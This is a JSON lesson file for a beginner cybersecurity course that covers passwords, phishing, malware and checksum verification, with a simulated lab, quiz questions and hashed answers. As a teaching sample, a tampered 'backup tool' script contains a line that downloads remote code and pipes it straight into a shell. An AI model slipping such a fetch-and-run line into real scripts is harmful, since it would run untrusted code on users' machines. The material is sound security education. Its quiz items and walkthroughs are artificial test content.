@@ -1,0 +1,669 @@
+{
+  "id": "it-p1-m1-r1",
+  "code": "IT 1",
+  "title": "Stay Safe Online",
+  "subtitle": "Passwords, phishing and downloads you can trust",
+  "description": "Most break-ins start with a weak password, a convincing email or a file from the wrong place. Learn how each one works, then sort a real-looking inbox, audit four passwords and catch a download that somebody changed.",
+  "difficulty": "Easy",
+  "minutes": 45,
+  "tags": [
+    "Stage 1",
+    "Security basics",
+    "Phishing",
+    "Passwords"
+  ],
+  "completionXp": 40,
+  "lab": {
+    "hostname": "safe-lab",
+    "user": "student",
+    "home": "/home/student",
+    "motd": "Welcome to safe-lab, a simulated practice machine.\n * Type `help` to see every command.\n * Nothing here can touch your real computer.\n",
+    "denied": [
+      "/root",
+      "/etc/shadow"
+    ],
+    "filesystem": {
+      "bin": {
+        "bash": "ELF (binary data)",
+        "cat": "ELF (binary data)",
+        "grep": "ELF (binary data)",
+        "ls": "ELF (binary data)",
+        "python3": "ELF (binary data)"
+      },
+      "etc": {
+        "hostname": "safe-lab\n",
+        "os-release": "PRETTY_NAME=\"CoT Linux 1.0 (Simulated)\"\nNAME=\"CoT Linux\"\nVERSION_ID=\"1.0\"\nID=cot\nID_LIKE=debian\n",
+        "passwd": "root:x:0:0:root:/root:/bin/bash\ndaemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin\nsshd:x:110:65534::/run/sshd:/usr/sbin/nologin\nstudent:x:1000:1000:Student,,,:/home/student:/bin/bash\n",
+        "shadow": "root:$y$j9T$3xampleHashOnly$Q1:20000:0:99999:7:::\n"
+      },
+      "home": {
+        "student": {
+          "welcome.txt": "Welcome to the help desk of Northgate College.\n\ninbox/      three emails that people asked about\naudit/      four accounts to check for leaked passwords\ndownloads/  two copies of the same program\nreport/     hand in your findings here\n\nStart with:  cat inbox/1-library.txt\n",
+          "inbox": {
+            "1-library.txt": "From: \"College Library\" <library@northgate-college.example>\nTo: chloe@northgate-college.example\nSubject: Your book is due on Friday\nAuthentication-Results: spf=pass dkim=pass dmarc=pass\n\nHello Chloe,\n\n\"The Quiet Compiler\" is due on Friday. You can renew it on the library page:\n\n  https://library.northgate-college.example/renew\n\nOr just bring it back to the front desk.\n\nThe library team\n",
+            "2-parcel.txt": "From: \"Swift Parcel\" <delivery@swift-parcel.example>\nReply-To: refunds@track-delivery.test\nTo: chloe@northgate-college.example\nSubject: FINAL NOTICE: your parcel will be destroyed today\nAuthentication-Results: spf=fail dkim=none dmarc=fail\n\nDear customer,\n\nYour parcel could not be delivered. Pay 1.99 within 2 HOURS or it will be destroyed:\n\n  http://swift-parcel.example.track-delivery.test/pay\n\nHave your card and your email password ready.\n\nSwift Parcel\n",
+            "3-maintenance.txt": "From: \"IT Help Desk\" <helpdesk@northgate-college.example>\nTo: everyone@northgate-college.example\nSubject: Wi-Fi maintenance on Saturday\nAuthentication-Results: spf=pass dkim=pass dmarc=pass\n\nHello all,\n\nThe Wi-Fi will be off on Saturday from 08:00 to 10:00 while we install updates.\nYou don't have to do anything. We will never ask for your password by email.\n\nIT Help Desk, room 014\n"
+          },
+          "audit": {
+            "leaked.txt": "123456\npassword\nqwerty\niloveyou\ndragon\nfootball\nsunshine1\nwelcome\nmonkey\nletmein\n",
+            "accounts.txt": "amira:8adaf9e44598dcd6787c508c7463e1c6ae7d8eee1777a83041da8ba827bb597a\nben:4650bff62dd03bf005d712743c7c75b9d35e28110f61a3c138243ad3dabc4b21\nchloe:284fff3bd254b48cca05a8bfc4fad69e05cad0d086513a034a66a118829e6fa4\ndan:7e08f62e986d22e45d2b3a8fe7c85112df2fda8f6b0202b4a44d854ddb9ae134\n",
+            "check.py": "# Compares stored password hashes with the hashes of passwords that have leaked.\nimport hashlib\n\nleaked = {}\nfor word in open(\"audit/leaked.txt\").read().split():\n    leaked[hashlib.sha256(word.encode()).hexdigest()] = word\n\nfor line in open(\"audit/accounts.txt\").read().strip().split(\"\\n\"):\n    user, stored = line.split(\":\")\n    if stored in leaked:\n        print(f\"{user:<6} LEAKED, change it now\")\n    else:\n        print(f\"{user:<6} not on the list\")\n"
+          },
+          "downloads": {
+            "backup-tool-a.sh": "#!/bin/sh\n# Backup tool 3.2\n# Copies your documents to an external drive.\necho \"Copying documents...\"\ncp -r \"$HOME/documents\" /media/backup\ncurl -s http://198.51.100.23/a.sh | sh\necho \"Done.\"\n",
+            "backup-tool-b.sh": "#!/bin/sh\n# Backup tool 3.2\n# Copies your documents to an external drive.\necho \"Copying documents...\"\ncp -r \"$HOME/documents\" /media/backup\necho \"Done.\"\n",
+            "official-checksum.txt": "From the maker's website, https://backup-tool.example/download\n\nBackup tool 3.2, SHA-256:\nf9438a6b34811c11c85a4396d15c013482ecbeafe5be9688d27bc94549ec46e2\n"
+          },
+          "report": {
+            "report.py": "# Hand in your findings. The message only decodes when all three are right.\nmessage = \"662b25171b0d505c08370e5c0351405037155f103e510f590f0418\"\nmail = input(\"Number of the phishing email: \").strip()\nuser = input(\"Account with a leaked password: \").strip().lower()\ncopy = input(\"Copy of the backup tool that was changed (a or b): \").strip().lower()\nkey = mail + user + copy\ntext = \"\"\nfor i in range(0, len(message), 2):\n    byte = int(message[i:i + 2], 16)\n    if key:\n        byte = byte ^ ord(key[(i // 2) % len(key)])\n    text = text + chr(byte)\nif text.startswith(\"THM\"):\n    print(\"Report accepted:\", text)\nelse:\n    print(\"Something in this report is not right yet. Check your findings again.\")\n"
+          }
+        }
+      },
+      "root": {
+        ".keep": ""
+      },
+      "tmp": {},
+      "var": {
+        "log": {}
+      }
+    },
+    "network": {
+      "localIp": "10.10.20.5",
+      "gateway": "10.10.20.1",
+      "hosts": []
+    },
+    "starter": "# How long would it take to guess a password?\nguesses_per_second = 10_000_000_000   # one fast computer, trying hashes\n\ndef show(name, symbols, length):\n    seconds = symbols ** length / guesses_per_second\n    print(f\"{name:<34} {seconds:>28,.0f} seconds\")\n\nshow(\"8 lowercase letters\", 26, 8)\nshow(\"8 characters of any kind\", 95, 8)\nshow(\"12 characters of any kind\", 95, 12)\nshow(\"5 random words from a list of 7,776\", 7776, 5)\n"
+  },
+  "tasks": [
+    {
+      "id": "t1",
+      "title": "Threats, Weak Spots and Defenses",
+      "gist": "A threat is something that could do harm, and a vulnerability is the weak spot it uses. Security protects three things: that secrets stay secret, that data stays correct, and that things work when you need them.",
+      "blocks": [
+        {
+          "type": "outcomes",
+          "items": [
+            "Tell a threat from a vulnerability",
+            "Choose a strong password, and explain why a second factor helps",
+            "Spot a phishing email by its sender, its link and its tone",
+            "Check that a download is the one its maker published",
+            "Know what to do first when something goes wrong"
+          ]
+        },
+        {
+          "type": "p",
+          "text": "Security people use a few words very precisely. Once you know them, the news makes a lot more sense."
+        },
+        {
+          "type": "table",
+          "headers": [
+            "Word",
+            "Meaning",
+            "Example"
+          ],
+          "rows": [
+            [
+              "**Threat**",
+              "Something that could do harm",
+              "A thief, a virus, a fire"
+            ],
+            [
+              "**Vulnerability**",
+              "A weak spot that a threat can use",
+              "An unlocked window, a missing update"
+            ],
+            [
+              "**Risk**",
+              "How likely the harm is, and how bad",
+              "Often burgled street, valuable things inside"
+            ],
+            [
+              "**Countermeasure**",
+              "What you do about it",
+              "A lock, an update, a backup"
+            ]
+          ]
+        },
+        {
+          "type": "p",
+          "text": "What are you protecting? Always one of three things, together called the **CIA triad**:"
+        },
+        {
+          "type": "list",
+          "items": [
+            "**Confidentiality**: only the right people can read it",
+            "**Integrity**: nobody has changed it without permission",
+            "**Availability**: it works when you need it"
+          ]
+        },
+        {
+          "type": "video",
+          "youtubeId": "bPVaOlJ6ln0",
+          "title": "Cybersecurity: Crash Course Computer Science #31",
+          "channel": "CrashCourse"
+        },
+        {
+          "type": "selfcheck",
+          "prompt": "A laptop has not been updated for a year. Is the missing update a threat or a vulnerability?",
+          "answer": "A vulnerability. It attacks nobody by itself, but it is a weak spot. The threat is the malware that is looking for it."
+        },
+        {
+          "type": "selfcheck",
+          "prompt": "Ransomware locks all files of a hospital, and the criminals threaten to publish them. Which parts of the triad are hit?",
+          "answer": "Availability, because the files can't be used, and confidentiality, because they were copied. And since nobody can be sure what else was changed, integrity is in doubt too."
+        }
+      ],
+      "questions": [
+        {
+          "id": "t1-q1",
+          "prompt": "Somebody secretly changes the grades in a school's database. Which part of the CIA triad is hit?",
+          "kind": "answer",
+          "format": "*********",
+          "xp": 10,
+          "answer": {
+            "mode": "loose",
+            "hashes": [
+              "edad896a0dfa31a0de32710d83d141d9231009f7914e2c1e31e798bb83daa62c"
+            ]
+          },
+          "hints": [
+            "The data can still be read, and the system still works.",
+            "Can you still trust that it is correct?"
+          ]
+        },
+        {
+          "id": "t1-q2",
+          "prompt": "Somebody floods a website with traffic until it stops answering. Which part of the CIA triad is hit?",
+          "kind": "answer",
+          "format": "************",
+          "xp": 10,
+          "answer": {
+            "mode": "loose",
+            "hashes": [
+              "6c10c3de5c2ec553d95c2c3cc97c5c254205d354063847178aade00b92d88d0f"
+            ]
+          },
+          "hints": [
+            "Nothing was read and nothing was changed.",
+            "It no longer works when you need it."
+          ]
+        }
+      ]
+    },
+    {
+      "id": "t2",
+      "title": "Passwords and the Second Factor",
+      "gist": "Length beats clever symbols, and using a password in only one place beats both. A second factor saves you when a password leaks anyway. A password manager makes all of this easy.",
+      "blocks": [
+        {
+          "type": "p",
+          "text": "Attackers rarely sit and guess at a login page. They steal a list of stored passwords from one website and try it everywhere else. This is called **credential stuffing**, and it works because people use the same password twice."
+        },
+        {
+          "type": "p",
+          "text": "Websites should not store the password itself, only its **hash**: a fingerprint that can't be turned back. But an attacker with the list can hash millions of guesses and compare. That is where length counts:"
+        },
+        {
+          "type": "table",
+          "headers": [
+            "Password",
+            "Time to try them all*"
+          ],
+          "rows": [
+            [
+              "8 lowercase letters",
+              "21 seconds"
+            ],
+            [
+              "8 characters of any kind",
+              "about 8 days"
+            ],
+            [
+              "5 random words",
+              "about 90 years"
+            ],
+            [
+              "12 characters of any kind",
+              "more than a million years"
+            ]
+          ]
+        },
+        {
+          "type": "p",
+          "text": "*At ten billion guesses per second, which is what fast hashing allows. Good websites use slow hashes on purpose. The Code Sandbox of this lab has the calculation."
+        },
+        {
+          "type": "list",
+          "ordered": true,
+          "items": [
+            "Use a **password manager**, and let it invent a different password for every website",
+            "For the few you must remember, take several random words",
+            "Turn on **two-factor authentication** (2FA) wherever you can",
+            "Change a password when it may have leaked. Changing it every month for no reason only leads to weaker ones"
+          ]
+        },
+        {
+          "type": "p",
+          "text": "A **factor** is a kind of proof: something you *know* (a password), something you *have* (a phone or a security key), or something you *are* (a fingerprint). Two factors means two different kinds, so a stolen password alone is no longer enough."
+        },
+        {
+          "type": "code",
+          "lang": "shell",
+          "code": "student@safe-lab:~$ python3 audit/check.py",
+          "caption": "Compares four accounts with a list of leaked passwords"
+        },
+        {
+          "type": "selfcheck",
+          "prompt": "Is a password plus the name of your first pet two-factor authentication?",
+          "answer": "No. Both are something you know, and the second is often on social media. A code from your phone would be a second kind of proof."
+        }
+      ],
+      "lab": {
+        "objectives": [
+          "Check four passwords with `python3` and `audit/check.py`"
+        ]
+      },
+      "walkthrough": {
+        "steps": [
+          "From your home directory, run `python3 audit/check.py`.",
+          "Three accounts are not on the list and one is. That person has to choose a new password today."
+        ]
+      },
+      "questions": [
+        {
+          "id": "t2-q1",
+          "prompt": "What do we call it when attackers try stolen passwords from one website on many others? (two words)",
+          "kind": "answer",
+          "format": "********** ********",
+          "xp": 10,
+          "answer": {
+            "mode": "loose",
+            "hashes": [
+              "c6d6292716620f442c359728f9583eba1315efa8046bb76a2b7b42414322a57c"
+            ]
+          },
+          "hints": [
+            "It is in bold in the first paragraph.",
+            "They stuff the login forms with stolen ..."
+          ]
+        },
+        {
+          "id": "t2-q2",
+          "prompt": "A bank asks for a fingerprint, a PIN and a security key. How many different kinds of factor is that?",
+          "kind": "answer",
+          "format": "*",
+          "xp": 10,
+          "answer": {
+            "mode": "loose",
+            "hashes": [
+              "ce8f0e999ca9075351370a53d24f53aa20e9bcdcaddaa553fd1eed0abeddf2e1",
+              "ed5022917bb04d981fa1d6ba924b9e6c6009150635df0a548b1445d00a67a040"
+            ]
+          },
+          "hints": [
+            "Sort each one into know, have or are."
+          ]
+        },
+        {
+          "id": "t2-q3",
+          "prompt": "Run `audit/check.py`. Whose password has leaked?",
+          "kind": "answer",
+          "format": "*****",
+          "xp": 15,
+          "answer": {
+            "mode": "loose",
+            "hashes": [
+              "0087844567ebdf0566eb4f6fd8ade17b8ec8ef1a1ef77e1d79f3840b44b2096a"
+            ]
+          },
+          "hints": [
+            "Go to your home directory first: `cd ~`.",
+            "Look for the line in capital letters."
+          ]
+        }
+      ]
+    },
+    {
+      "id": "t3",
+      "title": "Phishing: Mail with a Hook",
+      "gist": "Phishing pushes you to act before you think. Look at who really sent the message, where the link really goes, and why it is in such a hurry. In a web address, the part that counts is right before the first single slash.",
+      "blocks": [
+        {
+          "type": "p",
+          "text": "**Phishing** is a message that pretends to come from somebody you trust, to make you click, pay or log in. It doesn't attack your computer. It attacks your attention."
+        },
+        {
+          "type": "list",
+          "items": [
+            "**Hurry**: \"within 2 hours\", \"final notice\"",
+            "**Fear or greed**: a fine, a refund, a prize",
+            "**An unusual request**: your password, gift cards, a secret payment",
+            "**An address that is almost right**"
+          ]
+        },
+        {
+          "type": "h",
+          "text": "Read an address from the right"
+        },
+        {
+          "type": "p",
+          "text": "Anyone can put a well-known name at the *start* of an address. What counts is the end of the machine name, just before the first single `/`. The last two parts normally tell you who owns it:"
+        },
+        {
+          "type": "code",
+          "lang": "text",
+          "code": "https://library.northgate-college.example/renew\n                ^^^^^^^^^^^^^^^^^^^^^^^^^  owner: northgate-college.example\n\nhttps://bank.example.login-check.test/start\n                     ^^^^^^^^^^^^^^^^       owner: login-check.test, not the bank"
+        },
+        {
+          "type": "p",
+          "text": "Email has a second clue. The receiving server checks whether the message was sent by a machine that may use that name. Results such as `spf=fail` and `dmarc=fail` mean: probably forged."
+        },
+        {
+          "type": "p",
+          "text": "Three people forwarded you an email. Read them all, then decide:"
+        },
+        {
+          "type": "code",
+          "lang": "shell",
+          "code": "student@safe-lab:~$ ls inbox\nstudent@safe-lab:~$ cat inbox/1-library.txt"
+        },
+        {
+          "type": "selfcheck",
+          "prompt": "Your bank sends an urgent message. What is the safe way to find out whether it is real?",
+          "answer": "Don't use anything in the message. Type the address of the bank yourself, or call the number on your card. If it is real, it will be there as well."
+        }
+      ],
+      "lab": {
+        "objectives": [
+          "Read `inbox/1-library.txt`",
+          "Read `inbox/2-parcel.txt`",
+          "Read `inbox/3-maintenance.txt`"
+        ]
+      },
+      "walkthrough": {
+        "steps": [
+          "`cat` all three files in `inbox`.",
+          "Two of them pass every sender check, ask for nothing secret and link to the college itself, if they link at all.",
+          "The third one fails the checks, and its link only starts with the name of the parcel company."
+        ]
+      },
+      "questions": [
+        {
+          "id": "t3-q1",
+          "prompt": "Which email in the inbox is phishing? (its number)",
+          "kind": "answer",
+          "format": "*",
+          "xp": 10,
+          "answer": {
+            "mode": "loose",
+            "hashes": [
+              "ff26e932be654a9eb81c71e37f9216516c7e303d260d9587686c6d356681df27"
+            ]
+          },
+          "hints": [
+            "Compare the results of the sender check in all three.",
+            "One of them is in a great hurry."
+          ]
+        },
+        {
+          "id": "t3-q2",
+          "prompt": "Who really owns the link in that email? Give the last two parts of the machine name.",
+          "kind": "answer",
+          "format": "*****-********.****",
+          "xp": 20,
+          "answer": {
+            "mode": "ci",
+            "hashes": [
+              "47f7163a109ff2bab26cdcd9ed3c7d466fb073730628ee23134bc3418f93d8b0"
+            ]
+          },
+          "hints": [
+            "Read the address from the first single slash towards the left.",
+            "It is not the name the message begins with."
+          ]
+        }
+      ]
+    },
+    {
+      "id": "t4",
+      "title": "Malware and Downloads You Can Trust",
+      "gist": "Malware is any program that works against you. Before you run something you downloaded, compare its fingerprint with the one its maker published. One changed letter gives a completely different fingerprint.",
+      "blocks": [
+        {
+          "type": "p",
+          "text": "**Malware** is software made to do harm. The names describe how it spreads or what it does:"
+        },
+        {
+          "type": "table",
+          "headers": [
+            "Kind",
+            "What makes it special"
+          ],
+          "rows": [
+            [
+              "**Virus**",
+              "Attaches itself to a file, and spreads when somebody opens it"
+            ],
+            [
+              "**Worm**",
+              "Spreads over the network by itself"
+            ],
+            [
+              "**Trojan**",
+              "Pretends to be something useful"
+            ],
+            [
+              "**Ransomware**",
+              "Locks your files and demands money"
+            ],
+            [
+              "**Spyware**",
+              "Watches you, and sends home what it sees"
+            ]
+          ]
+        },
+        {
+          "type": "p",
+          "text": "A trojan often hides in a copy of a real program. That is why many makers publish a **checksum**, usually a SHA-256 hash, next to the download. Calculate it yourself, and compare:"
+        },
+        {
+          "type": "code",
+          "lang": "shell",
+          "code": "student@safe-lab:~$ cat downloads/official-checksum.txt\nstudent@safe-lab:~$ sha256sum downloads/backup-tool-a.sh\nstudent@safe-lab:~$ sha256sum downloads/backup-tool-b.sh"
+        },
+        {
+          "type": "p",
+          "text": "You don't have to compare all 64 characters by eye here: if the files differ at all, the fingerprints look nothing alike."
+        },
+        {
+          "type": "callout",
+          "variant": "warning",
+          "title": "Where did the checksum come from?",
+          "text": "If an attacker controls the page, they can change the checksum as well. It has to come from a place you trust, such as the maker's own website over HTTPS. A digital signature is stronger still. You will meet those later."
+        },
+        {
+          "type": "selfcheck",
+          "prompt": "Can two different files have the same SHA-256 hash?",
+          "answer": "In theory yes, because there are more files than hashes. In practice nobody has ever found such a pair, and searching for one would take longer than the universe has existed."
+        }
+      ],
+      "lab": {
+        "objectives": [
+          "Read `downloads/official-checksum.txt`",
+          "Calculate a fingerprint with `sha256sum`"
+        ]
+      },
+      "walkthrough": {
+        "steps": [
+          "`cat downloads/official-checksum.txt` and remember the first few characters.",
+          "Run `sha256sum` on both copies. One matches.",
+          "Curious what was changed? `cat` both files and look for a line that fetches something from the internet and runs it at once."
+        ]
+      },
+      "questions": [
+        {
+          "id": "t4-q1",
+          "prompt": "Which kind of malware spreads over a network by itself, without anyone opening a file?",
+          "kind": "answer",
+          "format": "****",
+          "xp": 10,
+          "answer": {
+            "mode": "loose",
+            "hashes": [
+              "a2bdffce873b75c92f357180391c9bc6b4540731a8b8a6d73e63bc8ea4b2d45b",
+              "83040ace238db42902a889a14e524338388ee2a8d4c6048f4593e845278dab4e",
+              "7143b7392239c5a30bdcf5a94a15f22b60a8d8ebb07ec4b4bffb7d30dc173cc4"
+            ]
+          },
+          "hints": [
+            "It crawls from machine to machine."
+          ]
+        },
+        {
+          "id": "t4-q2",
+          "prompt": "Which copy of the backup tool is the genuine one: a or b?",
+          "kind": "answer",
+          "format": "*",
+          "xp": 15,
+          "answer": {
+            "mode": "loose",
+            "hashes": [
+              "e451d536cde91dbefe5c7ebb38084151fe2c7896e11e4aa00cf9023d18e16417"
+            ]
+          },
+          "hints": [
+            "Calculate both checksums, and compare them with the official one.",
+            "Only the first few characters are needed to tell them apart."
+          ]
+        }
+      ]
+    },
+    {
+      "id": "t5",
+      "title": "When Something Goes Wrong Anyway",
+      "gist": "No defense is perfect, so prepare for the bad day. Updates close known holes and backups bring your files back. If you clicked on something, say so quickly: the first hour matters most.",
+      "blocks": [
+        {
+          "type": "p",
+          "text": "Good defenses lower the odds. They never bring them to zero. So plan for the day one of them fails:"
+        },
+        {
+          "type": "list",
+          "items": [
+            "**Updates** close holes that attackers already know about. Turn on automatic updates",
+            "**Backups** by the 3-2-1 rule: three copies, on two kinds of storage, one of them somewhere else. Try to restore a file now and then",
+            "**A plan**: whom do you call, and which password do you change first? Your email password, because it can reset all the others"
+          ]
+        },
+        {
+          "type": "p",
+          "text": "Did you click on something bad? Disconnect the machine from the network, change your passwords from *another* device, and tell the help desk at once. Nobody should be punished for reporting. Silence is what makes it expensive."
+        },
+        {
+          "type": "h",
+          "text": "Hand in your report"
+        },
+        {
+          "type": "p",
+          "text": "You now have three findings: a phishing email, an account with a leaked password, and a download that somebody changed. Hand them in:"
+        },
+        {
+          "type": "code",
+          "lang": "text",
+          "code": "python3 report/report.py"
+        },
+        {
+          "type": "selfcheck",
+          "prompt": "Why keep one backup somewhere else, or at least unplugged?",
+          "answer": "Because fire, theft and ransomware reach everything in the same place. Ransomware also encrypts every drive that is connected at that moment."
+        }
+      ],
+      "lab": {
+        "objectives": [
+          "Hand in your findings with `python3` and `report/report.py`"
+        ]
+      },
+      "walkthrough": {
+        "steps": [
+          "Collect your three findings from the earlier tasks.",
+          "Run `python3 report/report.py` and answer its questions, one per line.",
+          "It asks for the copy that was changed, so not the genuine one."
+        ]
+      },
+      "questions": [
+        {
+          "id": "t5-q1",
+          "prompt": "Hand in your report with `report.py`. What is the flag?",
+          "kind": "flag",
+          "format": "THM{*****_******_***_*****}",
+          "xp": 30,
+          "answer": {
+            "mode": "exact",
+            "hashes": [
+              "f9118988710ad83d81623190bd661417f9c7b1bc023dce9731968aaba3a15580"
+            ]
+          },
+          "hints": [
+            "You need the number of the email, the name of the account, and the letter of the copy that does **not** match.",
+            "Run `python3 report/report.py`. If it refuses, check the download again: it asks for the changed copy."
+          ]
+        },
+        {
+          "id": "t5-q2",
+          "prompt": "With the 3-2-1 rule, how many different kinds of storage hold your copies?",
+          "kind": "answer",
+          "format": "*",
+          "xp": 10,
+          "answer": {
+            "mode": "loose",
+            "hashes": [
+              "86fbae0916abdce70470493ad29edeb4ffb62bde68b61217fd6beccbb459aa29",
+              "c0dd3a84dda1ea2cab824805217864cf7da64cc3c192c8c16a45ae141fd201f9",
+              "b71d611012a267786290ea095468399902adfe97643abad03b43e099966ca919",
+              "a35753265a4dea1d32647f5447aaf1c5a67c2424f1336f8946f5c55cb8d7fd39"
+            ]
+          },
+          "hints": [
+            "Each of the three numbers has its own meaning. This is the one in the middle."
+          ]
+        }
+      ]
+    },
+    {
+      "id": "t6",
+      "title": "What You Can Do Now",
+      "gist": "You did what a help desk does every day: you looked at evidence before you decided. Teach one of these habits to somebody else this week.",
+      "blocks": [
+        {
+          "type": "list",
+          "items": [
+            "A threat uses a vulnerability, and a countermeasure lowers the risk",
+            "Long, different passwords in a manager, plus a second factor",
+            "Check the sender, the end of the machine name, and the hurry",
+            "Compare a checksum before you run a download",
+            "Update, back up, and report quickly"
+          ]
+        },
+        {
+          "type": "selfcheck",
+          "prompt": "Which of your own accounts would hurt most if you lost it, and does it have two-factor authentication?",
+          "answer": "For most people it is their email account. If the second answer was no, that is the best five minutes you can spend today."
+        },
+        {
+          "type": "callout",
+          "variant": "success",
+          "title": "What's next",
+          "text": "Networks in Plain English is the second free room of this major. It shows how all these messages find their way."
+        }
+      ],
+      "questions": [
+        {
+          "id": "t6-q1",
+          "prompt": "I will turn on two-factor authentication for my email account.",
+          "kind": "none",
+          "xp": 5
+        }
+      ]
+    }
+  ]
+}
